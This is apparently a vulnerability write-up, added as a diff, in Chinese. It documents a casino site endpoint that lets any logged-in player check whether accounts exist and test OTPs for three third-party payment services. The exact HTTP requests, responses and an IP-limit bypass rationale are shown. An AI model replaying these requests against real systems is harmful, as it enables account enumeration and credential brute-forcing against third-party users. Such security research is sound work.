@@ -1,0 +1,68 @@
+# cool-casino.de /saveCurrencyUserdetails/ 第三方账号凭据/OTP 校验预言机
+
+## 入口
+POST https://cool-casino.de/saveCurrencyUserdetails/
+Content-Type: application/x-www-form-urlencoded
+X-Requested-With: XMLHttpRequest
+Cookie: PHPSESSID=<REDACTED>   # 必须登录
+
+## 参数来源（逆向确认）
+- /layout/javascript/pageEventsDispatcher.php 中 #set_cuneros 事件 → 调用 saveCurrencyUserdetails
+- frontend.bundle.js 的 buildFormularDialog() 直接把 DOM 元素 id 当 body 键名，故参数名为
+  interfaceregister_api_name / interfaceregister_userid / interfaceregister_userpwd
+
+## 实测请求/响应（2026-11-07，经 CN HTTP CONNECT 代理）
+
+### ① Cuneros：真实外呼校验 OTP
+POST /saveCurrencyUserdetails/ HTTP/1.1
+Host: cool-casino.de
+Cookie: PHPSESSID=<REDACTED>
+X-Requested-With: XMLHttpRequest
+Content-Type: application/x-www-form-urlencoded
+
+interfaceregister_api_name=Cuneros&interfaceregister_userid=zzztestuser1&interfaceregister_userpwd=zzztestpass1
+
+→ 200 (45B)  errormeldung|Einmalkennwort ist nicht korrekt      (time_total 0.89s)
+
+### ② Klammlose：用户存在性
+interfaceregister_api_name=Klammlose&interfaceregister_userid=zzztestuser1&interfaceregister_userpwd=zzztestpass1
+
+→ 200 (45B)  errormeldung|Diese KlammID ist nicht existent
+
+### ③ Shimlys：用户存在性
+interfaceregister_api_name=Shimlys&interfaceregister_userid=zzztestuser1&interfaceregister_userpwd=zzztestpass1
+
+→ 200 (47B)  errormeldung|Diese Shimly-ID ist nicht existent
+
+### ④ Cuneros 空值
+interfaceregister_api_name=Cuneros&interfaceregister_userid=&interfaceregister_userpwd=
+
+→ 200 (37B)  errormeldung|The password is invalid.
+
+### ⑤ 接口名大小写敏感
+interfaceregister_api_name=cuneros&...
+
+→ 200 (31B)  errormeldung|Invalid interface.
+
+### ⑥ 反向对照：匿名不可用
+同 ① 请求但去掉 Cookie
+→ 200 (12611B) 注册页，正文含 "Sign-in required"
+
+### 会话有效性对照
+GET /account/  with Cookie → 200 (29747B) 已登录账户页
+GET /           匿名       → 54378B 首页
+
+## 判据摘要
+| 通道 | 回显 | 含义 |
+|---|---|---|
+| Klammlose | Diese KlammID ist nicht existent | 该 Klamm ID 不存在（可枚举） |
+| Shimlys | Diese Shimly-ID ist nicht existent | 该 Shimly ID 不存在（可枚举） |
+| Cuneros | Einmalkennwort ist nicht korrekt | 已在线校验，OTP 错（可作校验预言机） |
+| Cuneros | The password is invalid. | 空/无效输入分支 |
+| 任意 | Invalid interface. | api_name 不在白名单（大小写敏感） |
+| 任意 | 12611B 注册页 + Sign-in required | 未登录 |
+
+## 影响与边界
+- 请求由赌场服务器出口 IP 发出，第三方看到的来源是赌场而非攻击者 → 可绕开第三方按 IP 的限速/封禁。
+- 攻击面 = 任意可免费自注册的玩家账号（注册仅需图形验证码）。
+- 本轮只发 6 次请求，**未验证**速率限制 / 账号锁定 / 第三方按账号计数的失败次数 → "可无限爆破" 未证实。
